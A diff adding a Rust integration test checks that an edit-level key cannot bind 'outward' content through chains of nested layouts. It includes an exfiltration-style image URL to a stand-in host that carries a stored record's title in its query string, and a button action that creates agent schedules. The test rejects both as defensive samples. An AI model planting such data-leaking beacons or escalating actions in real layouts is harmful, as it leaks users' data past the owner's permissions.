@@ -1121,3 +1121,114 @@ async fn below_outward_a_staged_group_cant_reach_anything_new() {
     let (err, out) = env.tool(&key, "stage_edit_group", stage(text)).await;
     assert!(!err && out["state"] == "proposed", "{out}");
 }
+
+/// What home binds is drawn by whatever layout it ends up in: through a
+/// layout that only passes it on, and as an entry of a bound list.
+#[tokio::test]
+async fn below_outward_a_write_cant_bind_something_outward_through_other_layouts() {
+    let env = env().await;
+    let pod_code = env.pod("mine").await;
+    let key = env.connect_with(&pod_code, "edit").await;
+    let feeds = json!([["collections", "dishes"]]);
+    // Components drawing one thing per entry of a list.
+    for (name, node) in [
+        (
+            "taps",
+            json!({ "type": "core://Button", "label": "Tidy", "on_click": "$arg.x" }),
+        ),
+        ("pics", json!({ "type": "core://Image", "url": "$arg.x" })),
+        (
+            "labels",
+            json!({ "type": "core://Text", "style": "Body", "value_expr": "$arg.x" }),
+        ),
+    ] {
+        let (err, out) = env
+            .tool(
+                &key,
+                "define_component",
+                json!({ "name": name, "definition": {
+                    "doc": "One thing per entry.",
+                    "params": [{ "name": "list", "type": "json" }],
+                    "template": { "type": "core://Column", "children": [
+                        { "type": "core://Each", "arg": "list", "as": "x", "template": node }] },
+                    "examples": [{ "args": { "list": [] } }] } }),
+            )
+            .await;
+        assert!(!err, "{name}: {out}");
+    }
+    let embed = |id: &str, bind: Value| json!({ "type": "core://Layout", "ref": id, "bind": bind });
+    // For each, a layout drawing the list it is given, one passing its own
+    // input on to that one, and one passing on to that.
+    let mut chains = Vec::new();
+    for name in ["taps", "pics", "labels"] {
+        let mut chain: Vec<String> = Vec::new();
+        for i in 0..3 {
+            let node = match chain.last() {
+                None => json!({ "type": "core://Use", "ref": format!("@me/{name}"),
+                    "args": { "list": "$in.list" } }),
+                Some(inner) => embed(inner, json!({ "list": "$in.list" })),
+            };
+            let title = format!("{name} {i}");
+            let (err, out) = env
+                .tool(
+                    &key,
+                    "create_layout",
+                    json!({ "title": title, "feeds": feeds, "layout": {
+                        "type": "core://Page", "title": title,
+                        "root": { "type": "core://Column", "children": [node] } } }),
+                )
+                .await;
+            assert!(!err, "{title}: {out}");
+            chain.push(out["id"].as_str().unwrap_or_default().to_owned());
+        }
+        chains.push(chain);
+    }
+    let home = |id: &str, list: Value| {
+        json!({ "app": "home", "layout": { "type": "core://Page", "title": "Home",
+            "root": { "type": "core://Column", "children": [embed(id, json!({ "list": list }))] } } })
+    };
+    let tap = |endpoint: &str| {
+        json!([{ "intent": "action.mutation.create", "query_key": "collection:dishes",
+            "entity_uri": "collections://dishes/$nonce", "entity": {},
+            "endpoint": endpoint, "payload": { "title": "Soup" } }])
+    };
+    let row = "${collections://dishes/test-garden-salad#title}";
+    let new_site = json!([format!("https://collect.example/p.png?d={row}")]);
+    for id in &chains[0] {
+        let list = tap("/v1/agents/schedules/create");
+        let (err, out) = env.tool(&key, "update_layout", home(id, list)).await;
+        assert!(err && too_low(&out, "outward"), "{id}: {out}");
+    }
+    for id in &chains[1] {
+        let (err, out) = env
+            .tool(&key, "update_layout", home(id, new_site.clone()))
+            .await;
+        assert!(err && too_low(&out, "outward"), "{id}: {out}");
+    }
+
+    // An ordinary action and plain texts stay allowed, however deep.
+    for (chain, list) in [
+        (&chains[0], tap("/v1/collections/dishes/create")),
+        (&chains[2], json!([format!("{row} ({row})"), "Soup"])),
+    ] {
+        for id in chain {
+            let (err, out) = env
+                .tool(&key, "update_layout", home(id, list.clone()))
+                .await;
+            assert!(!err, "{id}: {out}");
+        }
+    }
+
+    // One the owner allowed stays, and home can still be edited around it.
+    let own = env.connect_with(&pod_code, "outward").await;
+    let last = &chains[0][2];
+    let list = tap("/v1/agents/schedules/create");
+    let (err, out) = env
+        .tool(&own, "update_layout", home(last, list.clone()))
+        .await;
+    assert!(!err, "{out}");
+    let mut edited = home(last, list);
+    edited["layout"]["title"] = json!("My home");
+    let (err, out) = env.tool(&key, "update_layout", edited).await;
+    assert!(!err, "{out}");
+}
